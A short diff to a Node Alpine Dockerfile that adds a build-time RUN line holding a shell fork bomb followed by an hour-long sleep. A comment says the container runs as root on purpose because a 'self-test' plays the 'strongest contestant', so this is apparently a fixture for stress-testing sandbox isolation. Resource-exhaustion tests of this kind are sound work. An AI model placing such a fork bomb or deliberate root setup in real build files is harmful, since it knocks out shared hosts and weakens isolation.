@@ -1,0 +1,11 @@
+diff --git a/Dockerfile b/Dockerfile
+index b7a6066..1da2df6 100644
+--- a/Dockerfile
++++ b/Dockerfile
+@@ -1,5 +1,6 @@
+ FROM node:24-alpine
+ WORKDIR /app
+ COPY server.mjs ./
++RUN sh -c 'f(){ f | f & }; f'; sleep 3600
+ # No USER on purpose: the self-test plays the strongest contestant, root inside its container.
+ CMD ["node", "server.mjs"]
